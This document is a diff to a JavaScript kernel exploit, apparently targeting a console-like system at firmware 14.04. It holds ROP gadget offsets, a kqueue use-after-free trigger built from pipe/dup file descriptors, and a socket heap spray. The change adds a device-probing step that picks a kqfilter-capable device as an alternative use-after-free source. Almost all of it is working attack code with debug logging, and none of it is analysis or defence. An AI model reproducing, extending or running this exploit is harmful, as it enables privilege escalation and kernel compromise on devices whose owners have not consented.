@@ -25,6 +25,7 @@ const K_1404 = {
 };
 
 let _is1404 = false;
+let _kqDevice = null;   
 
 const GADGETS = {
   pivot:  [0x0d2812, "488b67385fc3"],
@@ -307,33 +308,53 @@ function shooter(gad) {
   s.take = function (build, room) {
     this.why = null;
 
-    
-    say("    [take] step 1: pipe() ...");
-    const pipeBuf = alloc(8);
-    const pipeRv = sc(S.pipe, pipeBuf.at).i32;
-    if (pipeRv < 0) {
-      this.why = "pipe failed errno=" + host().errno();
-      return null;
-    }
-    const pipeR = pipeBuf.dv.getInt32(0, true);
-    const pipeW = pipeBuf.dv.getInt32(4, true);
-    say("    [take] step 1: pipe read=" + pipeR + " write=" + pipeW);
-    this.devs.push(pipeR);
-    this.devs.push(pipeW);
-
-    say("    [take] step 2: dup read-end for doomed ...");
-    const doomed = sc(S.dup, pipeR).i32;
-    say("    [take] step 2: doomed fd=" + doomed);
-    if (doomed < 0) {
-      this.why = "dup failed errno=" + host().errno();
-      return null;
-    }
-    
-    const watched = doomed;
-
     const unit = this.fired;
     STATE.units[unit] = true;
     this.fired++;
+
+    
+    const useDevice = !!_kqDevice;
+    let watched = -1;
+    let doomed = -1;
+    let pipeR = -1, pipeW = -1;
+
+    if (useDevice) {
+      
+      say("    [take] device path: " + _kqDevice);
+      const devFd = sc(S.open, cstr(_kqDevice).at, 0).i32;
+      if (devFd < 0) {
+        this.why = "device open failed: " + _kqDevice + " errno=" + host().errno();
+        return null;
+      }
+      say("    [take] step 1: device fd=" + devFd);
+      watched = devFd;
+      doomed = devFd;
+      
+    } else {
+      
+      say("    [take] pipe fallback (no kqfilter device found)");
+      say("    [take] step 1: pipe() ...");
+      const pipeBuf = alloc(8);
+      const pipeRv = sc(S.pipe, pipeBuf.at).i32;
+      if (pipeRv < 0) {
+        this.why = "pipe failed errno=" + host().errno();
+        return null;
+      }
+      pipeR = pipeBuf.dv.getInt32(0, true);
+      pipeW = pipeBuf.dv.getInt32(4, true);
+      say("    [take] step 1: pipe read=" + pipeR + " write=" + pipeW);
+      this.devs.push(pipeR);
+      this.devs.push(pipeW);
+
+      say("    [take] step 2: dup read-end for doomed ...");
+      doomed = sc(S.dup, pipeR).i32;
+      say("    [take] step 2: doomed fd=" + doomed);
+      if (doomed < 0) {
+        this.why = "dup failed errno=" + host().errno();
+        return null;
+      }
+      watched = doomed;
+    }
 
     say("    [take] step 3: kqueue ...");
     const q = sc(S.kqueue).i32;
@@ -361,7 +382,7 @@ function shooter(gad) {
                  + " errno " + host().errno();
       return null;
     }
-    say("    [take] all guards passed, proceeding to spray");
+    say("    [take] all guards passed (" + (useDevice ? "device" : "pipe") + "), proceeding to spray");
 
     const rop = alloc(room || 0x400);
     const frame = alloc(0x100);
@@ -385,12 +406,15 @@ function shooter(gad) {
     pokeAt(req, 24, body.at);
     req.dv.setUint32(32, TUNE.object, true);
 
-    const want = TUNE.seed;
-    for (let i = 0; i < want; i++) {
-      const d = sc(S.dup, pipeR).i32;
-      if (d < 0) break;
-      this.devs.push(d);
-      STATE.clones++;
+    
+    if (!useDevice) {
+      const want = TUNE.seed;
+      for (let i = 0; i < want; i++) {
+        const d = sc(S.dup, pipeR).i32;
+        if (d < 0) break;
+        this.devs.push(d);
+        STATE.clones++;
+      }
     }
 
     const socks = [];
@@ -436,9 +460,11 @@ function shooter(gad) {
     const t1 = (typeof performance !== "undefined") ? performance.now() : Date.now();
     this.window = t1 - t0;
     this.batched = batch;
-    for (let i = 0; i < TUNE.spare; i++) {
-      const d = sc(S.dup, pipeR).i32;
-      if (d >= 0) this.devs.push(d);
+    if (!useDevice) {
+      for (let i = 0; i < TUNE.spare; i++) {
+        const d = sc(S.dup, pipeR).i32;
+        if (d >= 0) this.devs.push(d);
+      }
     }
 
     this.sprayed = socks.length;
@@ -1178,6 +1204,11 @@ async function attempt(ctx, opts) {
           }
           say("[kq-probe] " + cpath + " " + tag + " multi=" + (extras.length + 1) + " *** HIT ***");
           for (let mi = 0; mi < extras.length; mi++) sc(S.close, extras[mi]);
+          
+          if (!_kqDevice && rr === 0 && extras.length >= 1) {
+            _kqDevice = cpath;
+            say("[kq-probe] >>> selected " + cpath + " as UAF device (kqfilter + multi-open)");
+          }
         } else {
           say("[kq-probe] " + cpath + " " + tag);
         }
@@ -1188,7 +1219,8 @@ async function attempt(ctx, opts) {
     say("[preflight] dipsw clone=" + (cloneOk ? "ok" : ("REFUSED errno=" + host().errno()))
         + " rdwr=" + (cloneFd0 < 0 && cloneFd1 >= 0 ? "needed" : "not-needed")
         + " multi-open=" + multiCount + "/4"
-        + " kqueue=" + (kqOk ? "ok" : "UNSUPPORTED"));
+        + " kqueue=" + (kqOk ? "ok" : "UNSUPPORTED")
+        + (_kqDevice ? " alt-device=" + _kqDevice : ""));
     if (!cloneOk) {
       say("[preflight] /dev/dipsw refused -- running device probe to find alternative UAF source");
       
@@ -1239,7 +1271,11 @@ async function attempt(ctx, opts) {
         say("[preflight] /dev/dipsw refused -- cannot continue until alternative spray is wired in");
         return false;
       }
-      say("[preflight] 14.04: dipsw refused but take() uses pipe+dup — continuing");
+      if (_kqDevice) {
+        say("[preflight] 14.04: using device " + _kqDevice + " for UAF (kqfilter confirmed)");
+      } else {
+        say("[preflight] 14.04: no kqfilter device found — pipe fallback (spray will likely miss)");
+      }
     }
   }
   
